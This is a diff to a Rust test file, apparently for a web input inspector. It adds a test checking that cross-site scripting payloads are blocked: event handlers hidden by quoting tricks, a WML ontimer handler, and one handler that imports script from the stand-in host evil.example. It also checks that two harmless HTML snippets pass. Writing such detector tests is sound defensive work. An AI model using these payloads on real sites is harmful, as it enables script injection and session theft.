@@ -21,6 +21,30 @@ fn passes(w: &Inspector, location: &str, v: &str) {
     assert!(s < BLOCK, "{location} {v:?} scored {s}");
 }
 
+/// An event handler where the tokenizer finds one: glued to a quoted value, after a `>`
+/// inside a quoted value, with a namespace prefix.
+#[test]
+fn event_handlers_as_the_tokenizer_reads_them() {
+    let w = Inspector::new();
+    for loc in ["query:q", "json.body"] {
+        for attack in [
+            "<x 1='1'onxxx=1",
+            "<x 1=\">\" onxxx=1",
+            "<p title=\">\"onmouseover=alert(1)>x</p>",
+            "<x a=\">\" b onpointerrawupdate=import('//evil.example/x.js')>",
+            "<x:template xmlns:x=\"http://www.wapforum.org/2001/wml\" x:ontimer=\"alert(1)\">",
+        ] {
+            blocks(&w, loc, attack);
+        }
+    }
+    for legit in [
+        "<a href=/help data-online=yes aria-label=\"Online help\">Help</a>",
+        "<div class=toggle data-on-click=menu v-on:click=open>Menu</div>",
+    ] {
+        passes(&w, "json.body", legit);
+    }
+}
+
 /// An SVG animation that writes script into an event handler attribute; animations of
 /// presentation attributes are drawings.
 #[test]
